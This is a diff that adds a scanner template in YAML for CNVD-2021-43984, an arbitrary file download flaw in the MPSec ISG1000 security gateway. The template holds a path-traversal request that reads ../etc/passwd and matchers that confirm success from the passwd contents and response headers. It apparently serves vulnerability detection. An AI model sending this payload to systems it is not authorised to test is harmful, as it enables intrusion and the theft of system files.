@@ -1,0 +1,32 @@
+id: CNVD-2021-43984
+info:
+  name: MPSec ISG1000 Security Gateway - Arbitrary File Download
+  severity: high
+  tags:
+  - cnvd2021
+  - cnvd
+  - mpsec
+  - maipu
+  - lfi
+  - isg
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/webui/?g=sys_dia_data_down&file_name=../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: header
+    condition: and
+    words:
+    - text/plain
+    - USGSESSID=
+  - type: status
+    status:
+    - 200
